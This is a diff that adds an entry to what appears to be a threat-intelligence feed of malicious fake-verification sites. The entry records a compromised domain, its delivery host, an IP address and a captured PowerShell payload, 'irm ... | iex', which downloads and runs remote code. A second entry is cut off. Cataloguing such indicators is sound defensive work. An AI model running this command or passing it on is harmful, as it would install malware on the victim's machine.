@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "medallure.co.uk",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4"
+    ],
+    "IP": [
+      "160.153.0.68"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4"
+    ],
+    "ReportId": "cmxf00957000e0omlyp4e670t",
+    "ScannedAt": "2026-12-08T17:53:51.402000+00:00"
+  },
+  {
     "UrlDomain": "bayspringsproductions.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
